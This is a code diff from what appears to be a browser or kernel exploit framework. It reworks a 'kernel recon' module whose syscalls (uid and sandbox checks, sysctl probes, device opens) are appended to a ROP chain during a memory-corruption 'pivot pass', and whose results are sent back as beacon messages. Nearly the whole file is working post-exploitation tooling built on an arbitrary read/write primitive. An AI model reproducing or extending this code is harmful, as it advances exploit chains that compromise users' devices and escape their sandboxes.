@@ -1,22 +1,17 @@
 //#region Kernel Recon — batched syscall-surface experiment (read-only)
-// Post-verdict native_call is unreliable (the pivot pass leaves the stage
-// machine spent: capture guards on a stale saved-return). So the recon rides
-// INSIDE the pivot pass instead: poc_run() is wrapped to append every recon
-// syscall to the batched ROP chain, which boot.js executes while the
-// machinery is healthy. Every result lands at RESULT_OFF + i*8 and all
-// buffers live in the stage heap; recon_report() then reads them back with
-// the plain stage DataView — zero native machinery after the verdict, so
-// the report can never fault the chain.
-//
-// Index contract: boot.js builds calls = [getpid] + poc_run() and stores each
-// call's rax at RESULT_OFF + i*8. KRECON_METAS[i] describes calls[i], so
-// METAS[0] = pid (boot's own getpid), METAS[1] = the notify request, and the
-// recon requests follow.
-//
-// Read-only discipline: sysctl size probes + reads, getuid/sandbox,
-// O_RDONLY opens that are never read from and left to the OS. A bad pointer
-// or missing node returns errno, never a crash.
-//
+// Injection contract: boot.js dynamically re-loads src/poc/payload.js inside
+// arw_main, and payload.js's poc_run re-declares poc_run — any wrapper here
+// would be clobbered. So payload.js's own poc_run calls krecon_build_requests()
+// (defined below; main.js loads this file before boot.js loads payload.js)
+// and appends the recon syscalls to the pivot-pass ROP chain. boot.js then
+// executes calls = [getpid] + [notify, ...recon] and stores each call's rax
+// at RESULT_OFF + i*8. KRECON_METAS[i] describes calls[i] 1:1:
+// [pid, skip(notify), ...recon].
+// recon_report() runs post-verdict and reads stage memory only — zero native
+// machinery, so the report cannot fault the chain.
+// Read-only discipline: sysctl probes/reads, getuid/sandbox, O_RDONLY opens
+// that are never read from. A bad pointer or missing node returns errno,
+// never a crash.
 // Beacon tags: KRECON-REPORT / KRECON-DONE, flushed per group.
 
 const KRECON_TOPLEVEL = 32; // sysctl top-level nodes mapped
@@ -25,7 +20,6 @@ const KRECON_PROCSUB = 24; // KERN_PROC subnodes mapped against pid 0
 
 const KRECON_REQUESTS = [];
 const KRECON_METAS = [];
-const KRECON_ORIGINAL_POC_RUN = typeof poc_run === 'function' ? poc_run : null;
 
 function krecon_ename(errno) {
   const names = { 1: 'EPERM', 2: 'ENOENT', 9: 'EBADF', 12: 'ENOMEM', 13: 'EACCES', 14: 'EFAULT', 22: 'EINVAL', 34: 'ERANGE', 78: 'ENOSYS' };
@@ -74,20 +68,16 @@ function krecon_string_arg(text) {
 }
 
 //#region plan builder — runs at pivot-pass time inside healthy machinery
-function recon_plan() {
+// Called by payload.js's poc_run. Returns the recon requests to append after
+// the notify. Metas: [pid, skip(notify), ...recon] matching calls =
+// [getpid, notify, ...recon].
+function krecon_build_requests() {
   KRECON_REQUESTS.length = 0;
   KRECON_METAS.length = 0;
 
-  // index 0 belongs to boot.js getpid — claim its slot for the report
+  // index 0 = boot.js getpid, index 1 = the notify request (payload.js)
   KRECON_METAS.push({ kind: 'val', name: 'pid' });
-
-  // the original POC notification (unchanged behavior)
-  if (KRECON_ORIGINAL_POC_RUN) {
-    for (const request of KRECON_ORIGINAL_POC_RUN()) {
-      KRECON_REQUESTS.push(request);
-      KRECON_METAS.push({ kind: 'skip', name: 'notify' });
-    }
-  }
+  KRECON_METAS.push({ kind: 'skip', name: 'notify' });
 
   // identity
   krecon_req(SYSCALL.getuid, [], { kind: 'val', name: 'uid' });
@@ -132,35 +122,10 @@ function recon_plan() {
     const path = krecon_string_arg(dev);
     krecon_req(SYSCALL.open, [path.buf, O_RDONLY, 0], { kind: 'val', name: 'open:' + dev });
   }
+
+  return KRECON_REQUESTS;
 }
 //#endregion
-
-// Wrap poc_run: the recon syscalls execute inside the pivot chain. Called
-// exactly once per page load by boot.js at the pivot pass. Return order:
-// [notify, ...recon] — boot.js prepends getpid, so the final calls array is
-// [getpid, notify, ...recon] and KRECON_METAS[i] describes calls[i] 1:1.
-function poc_run() {
-  const base = KRECON_ORIGINAL_POC_RUN ? KRECON_ORIGINAL_POC_RUN() : [];
-  recon_plan(); // KRECON_REQUESTS/METAS = recon-only after the pid slot
-
-  // reassemble so calls[i] <-> METAS[i]: [pid] + [skip per base] + recon metas
-  const metas = [KRECON_METAS[0]];
-  const combined = [];
-  for (const request of base) {
-    combined.push(request);
-    metas.push({ kind: 'skip', name: 'notify' });
-  }
-  for (let i = 1; i < KRECON_METAS.length; i++) {
-    combined.push(KRECON_REQUESTS[i - 1]);
-    metas.push(KRECON_METAS[i]);
-  }
-
-  KRECON_REQUESTS.length = 0;
-  for (const request of combined) KRECON_REQUESTS.push(request);
-  KRECON_METAS.length = 0;
-  for (const meta of metas) KRECON_METAS.push(meta);
-  return combined;
-}
 
 //#region report — post-verdict, stage-DataView only, zero native machinery
 function krecon_stage_hex(buf, length) {
@@ -186,6 +151,11 @@ function krecon_stage_string(buf, limit) {
 
 function krecon_stage_u32(buf, plus) {
   return stage_view.getUint32(buf - native_context.stage.backing + (plus || 0), true);
+}
+
+function krecon_probe_size(slot) {
+  const offset = slot - native_context.stage.backing;
+  return BigInt(stage_view.getUint32(offset, true)) | (BigInt(stage_view.getUint32(offset + 4, true)) << 32n);
 }
 
 function krecon_result(index) {
@@ -230,7 +200,7 @@ function recon_report() {
     } else if (meta.kind === 'probe') {
       if (signed < 0) group.push(meta.name + '=' + err);
       else {
-        const size = Number(BigInt.asIntN(64, krecon_probe_size(meta.size)));
+        const size = Number(krecon_probe_size(meta.size));
         group.push(meta.name + '=ok' + (size ? ':sz' + size : ''));
       }
       if (group.length >= 10) flush();
@@ -257,10 +227,5 @@ function recon_report() {
   flush();
   beacon('KRECON-DONE', 'requests=' + KRECON_METAS.length + '|pid=' + pid);
   flush_beacons();
-}
-
-function krecon_probe_size(slot) {
-  const offset = slot - native_context.stage.backing;
-  return BigInt(stage_view.getUint32(offset, true)) | (BigInt(stage_view.getUint32(offset + 4, true)) << 32n);
 }
 //#endregion
